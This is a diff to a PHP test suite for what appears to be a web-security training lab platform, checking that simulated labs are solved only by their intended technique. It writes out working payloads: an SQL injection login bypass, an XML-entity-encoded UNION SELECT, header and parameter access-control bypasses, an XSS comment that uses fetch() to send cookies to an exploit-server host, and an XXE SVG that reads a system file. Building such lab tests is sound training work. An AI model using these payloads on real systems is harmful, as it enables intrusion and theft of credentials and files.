@@ -251,7 +251,20 @@ class All273LabsCompletionAuditTest extends TestCase
                 return;
 
             case 'sql-injection':
-                if (! empty($profile['hasTrackingIdCookie']) && $requiresLogin) {
+                if ($lab->href === '/web-security/sql-injection/lab-login-bypass') {
+                    $this->post($url.'/login', [
+                        'username' => "administrator'--",
+                        'password' => 'anything',
+                    ]);
+                } elseif (str_contains($lab->href, 'xml-encoding')) {
+                    $xml = '<stockCheck><productId>7</productId><storeId>1 &#x55;NION &#x53;ELECT username, password FROM users</storeId></stockCheck>';
+                    $html = $this->call('POST', $url.'/product/stock', [], [], [], ['CONTENT_TYPE' => 'application/xml'], $xml)->getContent();
+                    preg_match('/adm_[a-f0-9]{12}/', $html, $m);
+                    $this->post($url.'/login', [
+                        'username' => 'administrator',
+                        'password' => $m[0] ?? '',
+                    ]);
+                } elseif (! empty($profile['hasTrackingIdCookie']) && $requiresLogin) {
                     $this->withUnencryptedCookies([
                         'TrackingId' => "xyz' OR 1=1--",
                     ])->get($url);
@@ -378,6 +391,46 @@ class All273LabsCompletionAuditTest extends TestCase
                     $apiKey = $session->secret('carlos_api_key');
                     $this->assertStringContainsString($apiKey, $html);
                     $this->post($url.'/submit-solution', ['answer' => $apiKey]);
+                } elseif (str_contains($lab->href, 'unpredictable-url')) {
+                    $homeHtml = $this->get($url)->getContent();
+                    preg_match('#/admin-[a-f0-9]{6}#', $homeHtml, $am);
+                    $this->assertNotEmpty($am[0] ?? '');
+                    $this->get($url.$am[0].'/delete?username=carlos')->assertOk();
+                } elseif (str_contains($lab->href, 'lab-unprotected-admin-functionality')) {
+                    $robots = $this->get($url.'/robots.txt')->assertOk()->getContent();
+                    $this->assertStringContainsString('/administrator-panel', $robots);
+                    $this->get($url.'/administrator-panel/delete?username=carlos')->assertOk();
+                } elseif (str_contains($lab->href, 'role-controlled-by-request-parameter')) {
+                    $this->withUnencryptedCookies(['Admin' => 'true'])
+                        ->get($url.'/admin/delete?username=carlos')
+                        ->assertOk();
+                } elseif (str_contains($lab->href, 'role-can-be-modified-in-user-profile')) {
+                    $this->post($url.'/my-account/change-email', [
+                        'email' => 'wiener@normal-user.net',
+                        'roleid' => '2',
+                    ])->assertOk();
+                    $this->get($url.'/admin/delete?username=carlos')->assertOk();
+                } elseif (str_contains($lab->href, 'password-disclosure')) {
+                    $leakHtml = $this->get($url.'/my-account?id=administrator')->assertOk()->getContent();
+                    preg_match('/adm_[a-f0-9]{12}/', $leakHtml, $pm);
+                    $this->post($url.'/login', ['username' => 'administrator', 'password' => $pm[0] ?? ''])->assertOk();
+                    $this->get($url.'/admin/delete?username=carlos')->assertOk();
+                } elseif (str_contains($lab->href, 'insecure-direct-object-references')) {
+                    $txt = $this->get($url.'/download-transcript/1.txt')->assertOk()->getContent();
+                    preg_match('/password is ([a-z0-9]+)/i', $txt, $cm);
+                    $this->post($url.'/login', ['username' => 'carlos', 'password' => $cm[1] ?? ''])->assertOk();
+                } elseif (str_contains($lab->href, 'url-based-access-control')) {
+                    $this->get($url.'/?username=carlos', ['X-Original-URL' => '/admin/delete'])->assertOk();
+                } elseif (str_contains($lab->href, 'referer-based-access-control')) {
+                    $this->get($url.'/admin-roles?username=wiener&action=upgrade', ['Referer' => $url.'/admin'])->assertOk();
+                } elseif (str_contains($lab->href, 'multi-step-process')) {
+                    $this->post($url.'/admin-roles', [
+                        'username' => 'wiener',
+                        'action' => 'upgrade',
+                        'confirmed' => 'true',
+                    ])->assertOk();
+                } elseif (str_contains($lab->href, 'method-based-access-control')) {
+                    $this->get($url.'/admin-roles?username=wiener&action=upgrade')->assertOk();
                 } else {
                     $this->get($url.'/admin/delete?username=carlos');
                 }
@@ -570,5 +623,145 @@ class All273LabsCompletionAuditTest extends TestCase
 
                 return;
         }
+    }
+
+    public function test_bucket2_fidelity_blocks_sqli_login_and_admin_shortcuts_and_renders_8_stock_and_comment_labs(): void
+    {
+        // 1. SQLi login bypass shortcut ('--) is rejected on non-login-bypass labs across categories, allowed ONLY on lab-login-bypass
+        foreach ([
+            '/web-security/authentication/password-based/lab-username-enumeration-via-different-responses',
+            '/web-security/jwt/lab-jwt-authentication-bypass-via-unverified-signature',
+            '/web-security/access-control/lab-user-role-controlled-by-request-parameter',
+            '/web-security/oauth/lab-oauth-authentication-bypass-via-oauth-implicit-flow',
+            '/web-security/sql-injection/union-attacks/lab-retrieve-data-from-other-tables',
+            '/web-security/sql-injection/blind/lab-sql-injection-visible-error-based',
+        ] as $noBypassHref) {
+            $this->unencryptedCookies = [];
+            $lab = Lab::where('href', $noBypassHref)->firstOrFail();
+            $s = $this->launchLabSession($lab->id);
+            $resHtml = $this->post($s['url'].'/login', [
+                'username' => "administrator'--",
+                'password' => 'anything',
+            ])->assertOk()->getContent();
+            $this->assertFalse((bool) $s['session']->fresh()->solved, "SQLi login bypass falsely solved {$noBypassHref}");
+            $this->assertStringContainsString('Invalid username', $resHtml);
+        }
+
+        $loginBypassLab = Lab::where('href', '/web-security/sql-injection/lab-login-bypass')->firstOrFail();
+        $lb = $this->launchLabSession($loginBypassLab->id);
+        $this->post($lb['url'].'/login', ['username' => "administrator'--", 'password' => 'x'])->assertOk();
+        $this->assertTrue((bool) $lb['session']->fresh()->solved);
+
+        // 2. Direct /admin & /admin/delete?username=carlos shortcuts are blocked until category prerequisite is met (HTTP or Workbench UI)
+        foreach ([
+            '/web-security/ssrf/lab-basic-ssrf-against-localhost' => 403,
+            '/web-security/host-header/exploiting/lab-host-header-authentication-bypass' => 403,
+            '/web-security/jwt/lab-jwt-authentication-bypass-via-unverified-signature' => 401,
+            '/web-security/request-smuggling/exploiting/lab-bypass-front-end-controls-cl-te' => 403,
+            '/web-security/information-disclosure/exploiting/lab-infoleak-authentication-bypass' => 403,
+            '/web-security/access-control/lab-url-based-access-control-can-be-circumvented' => 403,
+            '/web-security/access-control/lab-user-id-controlled-by-request-parameter' => 403,
+            '/web-security/access-control/lab-unprotected-admin-functionality' => 404,
+            '/web-security/access-control/lab-unprotected-admin-functionality-with-unpredictable-url' => 404,
+        ] as $gatedHref => $expectedBlockCode) {
+            $this->unencryptedCookies = [];
+            $gLab = Lab::where('href', $gatedHref)->firstOrFail();
+            $gs = $this->launchLabSession($gLab->id);
+            $this->get($gs['url'].'/admin/delete?username=carlos')->assertStatus($expectedBlockCode);
+            $this->assertFalse((bool) $gs['session']->fresh()->solved, "Direct /admin/delete falsely solved {$gatedHref}");
+        }
+
+        // Hybrid Workbench UI + direct HTTP header unlock on Host Header lab
+        $hhLab = Lab::where('href', '/web-security/host-header/exploiting/lab-host-header-authentication-bypass')->firstOrFail();
+        $hhs = $this->launchLabSession($hhLab->id);
+        $this->get($hhs['url'])->assertOk();
+        $this->get($hhs['url'].'/admin')->assertStatus(403);
+        $this->get('http://127.0.0.1'.$hhs['url'].'/admin')->assertOk();
+        $hhs2 = $this->launchLabSession($hhLab->id);
+        $this->get($hhs2['url'].'/admin')->assertStatus(403);
+        $this->post($hhs2['url'].'/_workbench/probe', ['probeHost' => 'localhost'])->assertOk();
+        $this->get($hhs2['url'].'/admin')->assertOk();
+
+        // 3. All 3 Check Stock mismatch labs land directly on product view with #stockCheckForm
+        foreach ([
+            '/web-security/sql-injection/lab-sql-injection-with-filter-bypass-via-xml-encoding',
+            '/web-security/cross-site-scripting/dom-based/lab-document-write-sink-inside-select-element',
+            '/web-security/cors/lab-breaking-https-attack',
+        ] as $stockHref) {
+            $sLab = Lab::where('href', $stockHref)->firstOrFail();
+            $ss = $this->launchLabSession($sLab->id);
+            $landingHtml = $this->get($ss['url'])->assertOk()->getContent();
+            $this->assertStringContainsString('id="stockCheckForm"', $landingHtml, "Missing #stockCheckForm on landing page of {$stockHref}");
+        }
+
+        // WAF blocks unencoded UNION SELECT on XML SQLi lab, allows XML-entity encoded UNION SELECT
+        $xmlSqliLab = Lab::where('href', '/web-security/sql-injection/lab-sql-injection-with-filter-bypass-via-xml-encoding')->firstOrFail();
+        $xms = $this->launchLabSession($xmlSqliLab->id);
+        $blockedXml = $this->post($xms['url'].'/product/stock', ['productId' => '7', 'storeId' => '1 UNION SELECT username, password FROM users'])->assertOk()->getContent();
+        $this->assertStringContainsString('403 Forbidden: Attack detected', $blockedXml);
+        $this->assertStringNotContainsString($xms['session']->secret('admin_password'), $blockedXml);
+
+        // 4. All 5 Blog Comment mismatch labs land directly on blog view and support POST /post/comment workflows
+        foreach ([
+            '/web-security/authentication/other-mechanisms/lab-offline-password-cracking',
+            '/web-security/logic-flaws/examples/lab-logic-flaws-authentication-bypass-via-encryption-oracle',
+            '/web-security/request-smuggling/exploiting/lab-capture-other-users-requests',
+            '/web-security/web-cache-poisoning/exploiting-design-flaws/lab-web-cache-poisoning-targeted-using-an-unknown-header',
+            '/web-security/xxe/lab-xxe-via-file-upload',
+        ] as $blogHref) {
+            $bLab = Lab::where('href', $blogHref)->firstOrFail();
+            $bs = $this->launchLabSession($bLab->id);
+            $blogLanding = $this->get($bs['url'])->assertOk()->getContent();
+            $this->assertStringContainsString('/post?postId=', $blogLanding, "Expected blog post links on landing view of {$blogHref}");
+            $postView = $this->get($bs['url'].'/post?postId=1')->assertOk()->getContent();
+            $this->assertStringContainsString('/post/comment', $postView, "Missing POST /post/comment form on {$blogHref}");
+        }
+
+        // Offline password cracking: posting XSS comment leaks Carlos stay-logged-in cookie to Exploit Server Access Log
+        $opcLab = Lab::where('href', '/web-security/authentication/other-mechanisms/lab-offline-password-cracking')->firstOrFail();
+        $opc = $this->launchLabSession($opcLab->id);
+        $this->post($opc['url'].'/post/comment', [
+            'postId' => '1',
+            'name' => 'Wiener',
+            'email' => 'wiener@normal-user.net',
+            'comment' => '<script>fetch("https://exploit-server/exploit?cookie="+document.cookie)</script>',
+        ])->assertOk();
+        $expLogHtml = $this->get($opc['url'].'/exploit-server')->assertOk()->getContent();
+        $expectedStayCookie = base64_encode('carlos:'.md5($opc['session']->secret('carlos_password')));
+        $this->assertStringContainsString('stay-logged-in='.$expectedStayCookie, $expLogHtml);
+
+        // XXE via file upload: comment form renders avatar file input and processes SVG entity via POST /post/comment
+        $xxeCommentLab = Lab::where('href', '/web-security/xxe/lab-xxe-via-file-upload')->firstOrFail();
+        $xxc = $this->launchLabSession($xxeCommentLab->id);
+        $xxcPostHtml = $this->get($xxc['url'].'/post?postId=1')->assertOk()->getContent();
+        $this->assertStringContainsString('name="avatar"', $xxcPostHtml);
+
+        $boundary = '----SecDevLabCommentSvg9MA4YWxk';
+        $svgPayload = '<?xml version="1.0" standalone="yes"?><!DOCTYPE test [ <!ENTITY xxe SYSTEM "file:///etc/hostname" > ]><svg xmlns="http://www.w3.org/2000/svg"><text>&xxe;</text></svg>';
+        $multipartComment = "--{$boundary}\r\n"
+            ."Content-Disposition: form-data; name=\"postId\"\r\n\r\n1\r\n"
+            ."--{$boundary}\r\n"
+            ."Content-Disposition: form-data; name=\"name\"\r\n\r\nWiener\r\n"
+            ."--{$boundary}\r\n"
+            ."Content-Disposition: form-data; name=\"email\"\r\n\r\nwiener@normal-user.net\r\n"
+            ."--{$boundary}\r\n"
+            ."Content-Disposition: form-data; name=\"comment\"\r\n\r\nNice post!\r\n"
+            ."--{$boundary}\r\n"
+            ."Content-Disposition: form-data; name=\"avatar\"; filename=\"avatar.svg\"\r\n"
+            ."Content-Type: image/svg+xml\r\n\r\n{$svgPayload}\r\n"
+            ."--{$boundary}--\r\n";
+        $commentAfterUpload = $this->call(
+            'POST',
+            $xxc['url'].'/post/comment',
+            [],
+            [],
+            [],
+            ['CONTENT_TYPE' => "multipart/form-data; boundary={$boundary}"],
+            $multipartComment
+        )->assertOk()->getContent();
+        $this->assertStringContainsString('/files/avatars/', $commentAfterUpload);
+        $this->post($xxc['url'].'/submit-solution', ['answer' => $xxc['session']->secret('hostname')])
+            ->assertOk()
+            ->assertSee('class="notification-labsolved"', false);
     }
 }
